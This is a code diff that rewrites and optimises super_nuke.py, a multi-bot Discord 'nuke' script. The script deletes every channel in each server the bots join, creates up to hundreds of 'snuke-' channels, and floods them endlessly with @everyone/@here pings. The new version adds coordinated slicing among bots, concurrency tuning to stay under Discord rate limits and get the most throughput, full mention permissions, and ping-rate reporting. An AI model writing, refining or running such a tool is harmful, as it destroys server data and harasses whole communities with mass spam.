@@ -1,83 +1,217 @@
 """
-super_nuke.py — Super Nuke (MAX SPEED)
+super_nuke.py — multi-bot channel saturation.
+
+Each bot owns a slice of the guild's channel budget. Phase 1 clears the
+deck, phase 2 claims the slice, phase 3 floods it forever with the message
+pool from BOT_MESSAGES (``||`` separated). Every fan-out is bounded by
+core.bounded_map, so ten bots never stack a thousand live HTTP tasks.
 """
 
+from __future__ import annotations
+
 import asyncio
-import discord
 import os
-import random
+import time
 
-BOT_TOKEN = os.environ["BOT_TOKEN"]
+import discord
+
+from core import (
+    FAILED,
+    GOVERNOR,
+    THROUGHPUT,
+    bounded_map,
+    call,
+    channel_snapshot,
+    log,
+    pick,
+    render,
+    sendable_text_channels,
+)
+
 BOT_INDEX = int(os.environ.get("BOT_INDEX", "0"))
-BOT_COUNT = int(os.environ.get("BOT_COUNT", "5"))
-TOTAL_CHANNELS = 250
-RAW_MSGS = os.environ.get("BOT_MESSAGES", "@everyone @here NUKE").split("||")
-PING_MESSAGES = [m.strip() for m in RAW_MSGS if m.strip()]
-if not PING_MESSAGES:
-    PING_MESSAGES = ["@everyone @here SUPER NUKE"]
+BOT_COUNT = max(1, int(os.environ.get("BOT_COUNT", "5")))
+TOTAL_CHANNELS = max(1, min(int(os.environ.get("SN_CHANNELS", "250")), 500))
+CONCURRENCY = max(1, min(int(os.environ.get("SN_CONCURRENCY", "16")), 40))
+# Channels written to at once during the flood. The per-channel bucket is the
+# only per-channel ceiling, so more channels in flight means more of the bot's
+# 50 req/s global can be used.
+FLOOD_CONCURRENCY = max(1, min(int(os.environ.get("SN_FLOOD_CONCURRENCY", "64")), 100))
+# 0 keeps the classic behaviour: flood until the process is killed. Anything
+# above zero turns the run into a measured burst that drains and exits.
+SECONDS = max(0, int(os.environ.get("SN_SECONDS", "0") or 0))
+TOKEN = os.environ.get("BOT_TOKEN", "")
 
-CHANNELS_PER_BOT = TOTAL_CHANNELS // BOT_COUNT
-START_IDX = BOT_INDEX * CHANNELS_PER_BOT
-END_IDX = START_IDX + CHANNELS_PER_BOT
+RAW_MESSAGES = os.environ.get("BOT_MESSAGES", "@everyone @here NUKE")
+MESSAGE_POOL = [part.strip() for part in RAW_MESSAGES.split("||") if part.strip()]
+if not MESSAGE_POOL:
+    MESSAGE_POOL = ["@everyone @here SUPER NUKE"]
 
-intents = discord.Intents.default()
-intents.guilds = True
-intents.messages = True
-intents.message_content = True
+TAG = f"[SN-Bot{BOT_INDEX + 1}]"
+CHANNELS_PER_BOT = max(1, TOTAL_CHANNELS // BOT_COUNT)
+START = BOT_INDEX * CHANNELS_PER_BOT
+END = min(START + CHANNELS_PER_BOT, TOTAL_CHANNELS)
 
+MENTIONS = discord.AllowedMentions(everyone=True, roles=True, users=True)
+intents = discord.Intents.all()
 bot = discord.Client(intents=intents)
-TAG = f"[SN-Bot{BOT_INDEX+1}]"
-total_pings = 0
+
+
+async def clear_deck(guild: discord.Guild, snapshot: list | None = None) -> None:
+    # Each bot deletes its own slice of the snapshot instead of all of them:
+    # five bots deleting the same channel is four guaranteed 404s and four
+    # wasted global-limit tokens. The caller passes the snapshot so it can be
+    # taken before any creates run — otherwise this phase races claim_slice and
+    # deletes the channels it just made.
+    channels = (snapshot if snapshot is not None else channel_snapshot(guild))
+    channels = channels[BOT_INDEX::BOT_COUNT]
+    deleted, _ = await bounded_map(
+        lambda channel: call(lambda: channel.delete(reason="super-nuke"), label=TAG),
+        channels,
+        concurrency=CONCURRENCY,
+        label=f"{TAG} clear",
+        progress_every=25,
+    )
+    log(TAG, f"cleared {deleted}/{len(channels)} channels")
+
+
+async def claim_slice(guild: discord.Guild) -> int:
+    # Idempotent top-up: a clear pass that lost channels to the delete bucket
+    # leaves snuke-XXX behind, and minting the whole slice again would grow the
+    # guild on every run. Names are the identity here, so skip what already
+    # exists.
+    have = {channel.name for channel in guild.channels}
+    todo = [index for index in range(START, END) if f"snuke-{index:03d}" not in have]
+
+    def make(index: int):
+        return call(
+            lambda: guild.create_text_channel(f"snuke-{index:03d}", reason="super-nuke"),
+            label=TAG,
+        )
+
+    created, _ = await bounded_map(
+        make,
+        todo,
+        concurrency=CONCURRENCY,
+        label=f"{TAG} create",
+        progress_every=10,
+    )
+    log(TAG, f"claimed {created} channels [{START}:{END}) · {len(todo)} needed")
+    return created
+
+
+async def flood(guild: discord.Guild) -> dict:
+    channels = sendable_text_channels(guild)
+    if not channels:
+        log(TAG, "nothing to flood")
+        return {"pings": 0, "messages": 0}
+
+    sent = {"n": 0}
+    pings = {"n": 0}
+    started = time.perf_counter()
+    stop = asyncio.Event()
+
+    async def reporter() -> None:
+        while not stop.is_set():
+            try:
+                await asyncio.wait_for(stop.wait(), timeout=5.0)
+                return
+            except asyncio.TimeoutError:
+                pass
+            elapsed = max(time.perf_counter() - started, 0.01)
+            log(
+                TAG,
+                f"{pings['n']} pings · {sent['n'] / elapsed:.1f} msg/s average · "
+                f"{THROUGHPUT.rate('ping'):.0f} ping/s now · gov={GOVERNOR.rps:.0f}rps "
+                f"· {len(channels)} channels",
+            )
+
+    async def blast_one(channel: discord.TextChannel) -> None:
+        if stop.is_set():
+            return
+        body = pick(MESSAGE_POOL)
+        result = await call(
+            lambda: channel.send(body, allowed_mentions=MENTIONS),
+            label=TAG,
+        )
+        if result is FAILED:
+            return
+        sent["n"] += 1
+        THROUGHPUT.record("ping")
+        pings["n"] += 1
+
+    monitor = asyncio.create_task(reporter())
+    if SECONDS:
+        # Bounded burst: the timer instead of an operator's Ctrl+C. Useful for
+        # benchmark runs and for the GUI's timed mode.
+        async def cutoff() -> None:
+            await asyncio.sleep(SECONDS)
+            stop.set()
+        asyncio.create_task(cutoff())
+    # One message per channel per pass, spread by a worker pool. The naive
+    # version — one worker looping its own channel — hammers every channel's
+    # 5-per-5s bucket at once, eats 429s, and collapses the governor. A pass
+    # over 250 channels takes ~5s at the global limit, which is exactly the
+    # pace the per-channel bucket allows.
+    try:
+        while not stop.is_set():
+            await bounded_map(
+                blast_one, channels,
+                concurrency=min(FLOOD_CONCURRENCY, max(1, len(channels))),
+                label=f"{TAG} flood",
+                progress_every=0,
+            )
+    except asyncio.CancelledError:
+        raise
+    finally:
+        stop.set()
+        monitor.cancel()
+        await asyncio.gather(monitor, return_exceptions=True)
+    elapsed = max(time.perf_counter() - started, 0.01)
+    summary = {
+        "pings": pings["n"],
+        "messages": sent["n"],
+        "channels": len(channels),
+        "seconds": round(elapsed, 1),
+        "per_s": round(pings["n"] / elapsed, 1),
+    }
+    log(TAG, f"flood done: {summary}")
+    return summary
+
+
+async def nuke_guild(guild: discord.Guild) -> None:
+    # Snapshot first, then clear and claim in parallel. The snapshot is taken
+    # before any create, so the delete list cannot contain a channel this bot
+    # just made.
+    snapshot = channel_snapshot(guild)
+    await asyncio.gather(clear_deck(guild, snapshot), claim_slice(guild))
+    if sendable_text_channels(guild):
+        await flood(guild)
 
 
 @bot.event
-async def on_ready():
-    print(f"{TAG} Ready - {bot.user}")
-    for guild in bot.guilds:
-        print(f"{TAG} Nuking...")
-        
-        # Delete all channels
-        await asyncio.gather(*[ch.delete() for ch in guild.channels if isinstance(ch, discord.TextChannel)], return_exceptions=True)
-        await asyncio.sleep(1)
-        
-        # Create my channels fast
-        my_channels = []
-        for i in range(START_IDX, END_IDX):
-            try:
-                ch = await guild.create_text_channel(f"snuke-{i}")
-                my_channels.append(ch)
-            except:
-                await asyncio.sleep(0.2)
-        print(f"{TAG} Created {len(my_channels)} channels")
-        
-        # SPAM FULL SPEED - send to ALL channels in a batch
-        while True:
-            try:
-                # Send one message to every channel simultaneously
-                msg = random.choice(PING_MESSAGES)
-                await asyncio.gather(
-                    *(ch.send(msg) for ch in my_channels),
-                    return_exceptions=True
-                )
-                global total_pings
-                total_pings += len(my_channels)
-                if total_pings % 500 == 0:
-                    print(f"{TAG} {total_pings} pings sent")
-            except:
-                await asyncio.sleep(0.5)
+async def on_ready() -> None:
+    log(TAG, f"ready as {bot.user}")
+    guilds = list(bot.guilds)
+    await asyncio.gather(*(nuke_guild(guild) for guild in guilds))
+    if SECONDS:
+        # A timed run is a batch: close the gateway so the launcher gets an
+        # exit code instead of a process that sits on the socket forever.
+        await bot.close()
+        log(TAG, "gateway closed — exiting")
 
 
 @bot.event
-async def on_guild_channel_create(channel):
-    if isinstance(channel, discord.TextChannel) and channel.guild:
-        try:
-            await channel.send(random.choice(PING_MESSAGES))
-            global total_pings
-            total_pings += 1
-        except:
-            pass
+async def on_guild_channel_create(channel: discord.abc.GuildChannel) -> None:
+    if isinstance(channel, discord.TextChannel) and channel.guild is not None:
+        await call(
+            lambda: channel.send(pick(MESSAGE_POOL), allowed_mentions=MENTIONS),
+            label=TAG,
+        )
 
 
 if __name__ == "__main__":
-    print(f"{TAG} Initializing Super Nuke ({BOT_INDEX+1}/{BOT_COUNT})")
-    bot.run(BOT_TOKEN)
+    if not TOKEN:
+        log(TAG, "no BOT_TOKEN in environment")
+        raise SystemExit(1)
+    log(TAG, f"starting ({BOT_INDEX + 1}/{BOT_COUNT})")
+    bot.run(TOKEN)
